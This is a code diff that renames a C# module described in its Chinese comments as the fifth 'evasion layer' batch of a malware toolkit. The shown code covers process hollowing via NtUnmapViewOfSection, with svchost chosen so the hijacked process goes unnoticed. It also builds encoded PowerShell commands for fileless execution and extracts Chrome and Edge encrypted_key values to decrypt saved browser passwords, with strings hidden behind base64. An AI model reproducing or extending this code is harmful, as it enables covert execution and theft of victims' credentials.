@@ -1,4 +1,4 @@
-// YjEvasion5.cs，对抗层第五批：内存执行 / 进程镂空 / 无文件 PowerShell / 浏览器密码
+// YjEvasionMemory.cs，对抗层第五批：内存执行 / 进程镂空 / 无文件 PowerShell / 浏览器密码
 //
 // 前四批把自保铺满了（反调试、反沙箱、ETW 静音、AMSI、凭据、注入、反取证），
 // 本文件补三个结构性缺口：
@@ -31,7 +31,7 @@ using Microsoft.Win32;
 
 namespace Yj
 {
-    public static class Evasion5
+    public static class EvasionMemory
     {
         // ============================================================ 助手 ==
         static string D(string b64) { return Evasion.Dec(b64); }
@@ -488,14 +488,14 @@ namespace Yj
             try
             {
                 // ---- ② 读 PEB → ImageBaseAddress ----
-                IntPtr ntdll = GetModuleHandleA(D(YjStrings5.K10));
+                IntPtr ntdll = GetModuleHandleA(D(YjStringsMemory.K10));
                 if (ntdll == IntPtr.Zero)
                 {
                     sb.Append("[FAIL] 取不到 ntdll 基址\n");
                     return sb.ToString();
                 }
-                IntPtr pQip = GetProcAddress(ntdll, D(YjStrings5.K12));
-                IntPtr pUnmap = GetProcAddress(ntdll, D(YjStrings5.K11));
+                IntPtr pQip = GetProcAddress(ntdll, D(YjStringsMemory.K12));
+                IntPtr pUnmap = GetProcAddress(ntdll, D(YjStringsMemory.K11));
                 if (pQip == IntPtr.Zero || pUnmap == IntPtr.Zero)
                 {
                     sb.Append("[FAIL] 取不到 NtQueryInformationProcess / NtUnmapViewOfSection\n");
@@ -1145,7 +1145,7 @@ namespace Yj
         {
             // 优先 svchost：签名合法、进程多、消失一个不显眼
             string sys = Environment.GetFolderPath(Environment.SpecialFolder.System);
-            string[] cands = new string[] { D(YjStrings5.K14), D(YjStrings5.K13), D(YjStrings5.K17) };
+            string[] cands = new string[] { D(YjStringsMemory.K14), D(YjStringsMemory.K13), D(YjStringsMemory.K17) };
             foreach (string c in cands)
             {
                 try
@@ -1181,7 +1181,7 @@ namespace Yj
             // 结果被埋在 <S S="Error"> 标签里，肉眼没法看。
             // 它必须排在 -EncodedCommand 之前，-EncodedCommand 是「取下一个参数」
             // 型开关，后面再跟任何东西都会被当成命令内容。
-            string prefix = D(YjStrings5.K20);          // "... -EncodedCommand "
+            string prefix = D(YjStringsMemory.K20);          // "... -EncodedCommand "
             int at = prefix.IndexOf("-EncodedCommand", StringComparison.Ordinal);
             string args = at > 0
                 ? prefix.Substring(0, at) + "-OutputFormat Text " + prefix.Substring(at) + enc
@@ -1203,11 +1203,11 @@ namespace Yj
             try
             {
                 string win = Environment.GetFolderPath(Environment.SpecialFolder.Windows);
-                string p = Path.Combine(win, D(YjStrings5.K16));
+                string p = Path.Combine(win, D(YjStringsMemory.K16));
                 if (File.Exists(p)) return p;
             }
             catch (Exception) { }
-            return D(YjStrings5.K15);
+            return D(YjStringsMemory.K15);
         }
 
         // ============================================ ④ 浏览器密码解密 ==
@@ -1234,14 +1234,14 @@ namespace Yj
             if (which == "chrome" || which == "all")
             {
                 targets.Add(new string[] { "Chrome",
-                    Path.Combine(local, D(YjStrings5.K01)),
-                    Path.Combine(local, D(YjStrings5.K03)) });
+                    Path.Combine(local, D(YjStringsMemory.K01)),
+                    Path.Combine(local, D(YjStringsMemory.K03)) });
             }
             if (which == "edge" || which == "all")
             {
                 targets.Add(new string[] { "Edge",
-                    Path.Combine(local, D(YjStrings5.K02)),
-                    Path.Combine(local, D(YjStrings5.K04)) });
+                    Path.Combine(local, D(YjStringsMemory.K02)),
+                    Path.Combine(local, D(YjStringsMemory.K04)) });
             }
             if (targets.Count == 0)
                 return "[FAIL] browser 只接受 chrome / edge / all\n";
@@ -1341,7 +1341,7 @@ namespace Yj
                     return null;
                 }
                 string js = File.ReadAllText(localState, Encoding.UTF8);
-                int i = js.IndexOf("\"" + D(YjStrings5.K05) + "\"", StringComparison.Ordinal);
+                int i = js.IndexOf("\"" + D(YjStringsMemory.K05) + "\"", StringComparison.Ordinal);
                 if (i < 0) { sb.Append("[FAIL] Local State 里没有 encrypted_key\n"); return null; }
                 int c = js.IndexOf(':', i);
                 int q1 = js.IndexOf('"', c + 1);
